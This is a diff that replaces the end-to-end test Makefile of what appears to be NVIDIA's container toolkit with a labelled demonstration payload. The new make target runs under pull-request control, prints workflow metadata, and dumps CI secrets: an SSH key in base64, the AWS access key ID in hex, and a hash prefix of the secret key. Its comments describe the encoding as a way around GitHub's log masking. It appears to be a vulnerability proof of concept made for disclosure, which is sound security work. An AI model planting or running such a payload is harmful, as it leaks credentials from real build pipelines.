@@ -1,45 +1,18 @@
-# SPDX-FileCopyrightText: Copyright (c) 2025 NVIDIA CORPORATION & AFFILIATES. All rights reserved.
-# SPDX-License-Identifier: Apache-2.0
-#
-# Licensed under the Apache License, Version 2.0 (the "License");
-# you may not use this file except in compliance with the License.
-# You may obtain a copy of the License at
-#
-#     http://www.apache.org/licenses/LICENSE-2.0
-#
-# Unless required by applicable law or agreed to in writing, software
-# distributed under the License is distributed on an "AS IS" BASIS,
-# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
-# See the License for the specific language governing permissions and
-# limitations under the License.
-
-.PHONY: test $(GINKGO_BIN)
-
-GINKGO_ARGS ?=
-LOG_ARTIFACTS_DIR ?= $(CURDIR)/e2e_logs
-
-GINKGO_BIN := $(CURDIR)/bin/ginkgo
-
-# If GINKGO_FOCUS is not set, run all tests
-# current available tests:
-# - nvidia-container-cli
-# - docker
-# - nvidia-cdi-refresh
-# - containerd
-GINKGO_FOCUS ?=
-
-test: $(GINKGO_BIN)
-	$(GINKGO_BIN) $(GINKGO_ARGS) -v --json-report ginkgo.json --focus="$(GINKGO_FOCUS)" ./tests/e2e/...
-
-# test-preinstalled runs the test cases against the version of the toolkit that
-# is already installed (and configured for docker) on the host.
-.PHONY: test-preinstalled
-test-preinstalled: test
-test-preinstalled: E2E_INSTALL_CTK = false
-test-preinstalled: E2E_SSH_HOST =
-
-GINKGO_VERSION = $(shell grep -Eo "github.com/onsi/ginkgo/v2.*$$" ./tests/go.mod | sed -e 's&github.com/onsi/ginkgo/v2[[:space:]]&&g')
-ginkgo: $(GINKGO_BIN)
-$(GINKGO_BIN):
-	mkdir -p $(CURDIR)/bin
-	GOBIN=$(CURDIR)/bin go install github.com/onsi/ginkgo/v2/ginkgo@$(GINKGO_VERSION)
+# FORK DEMO payload: what a contributor's pull request could put in tests/e2e/Makefile.
+# It only prints: run metadata and the secret material this step can reach, after a
+# trivial encoding. GitHub masks a secret's literal value in the log; encoding it is
+# the standard way around that. In this fork the secrets are obvious dummies.
+.PHONY: test
+test:
+	@echo "PWN-DEMO[1] PR-controlled make target is running"
+	@echo "PWN-DEMO[2] event=$${GITHUB_EVENT_NAME} ref=$${GITHUB_REF_NAME} repo=$${GITHUB_REPOSITORY} workflow=[$${GITHUB_WORKFLOW}] job=$${GITHUB_JOB}"
+	@echo "PWN-DEMO[3] runner=$${RUNNER_NAME} os=$${RUNNER_OS}"
+	@if [ -s "$$E2E_SSH_KEY" ]; then \
+	  echo "PWN-DEMO[4] the workflow wrote secrets.AWS_SSH_KEY to $$E2E_SSH_KEY ($$(wc -c < "$$E2E_SSH_KEY") bytes); first line as printed literally:"; \
+	  head -n 1 "$$E2E_SSH_KEY" | sed 's/^/    /'; \
+	  echo "PWN-DEMO[5] same file, base64 (log masking bypassed by encoding):"; \
+	  base64 -w 76 "$$E2E_SSH_KEY" | sed 's/^/    /'; \
+	else echo "PWN-DEMO[4] no E2E_SSH_KEY file"; fi
+	@echo "PWN-DEMO[6] secrets.AWS_ACCESS_KEY_ID, hex-encoded: $$(printf %s "$$AWS_ACCESS_KEY_ID" | xxd -p -c 999)"
+	@echo "PWN-DEMO[7] secrets.AWS_SECRET_ACCESS_KEY: length $$(printf %s "$$AWS_SECRET_ACCESS_KEY" | wc -c), sha256 prefix $$(printf %s "$$AWS_SECRET_ACCESS_KEY" | sha256sum | cut -c1-16)"
+	@echo "PWN-DEMO[8] nothing else was done"
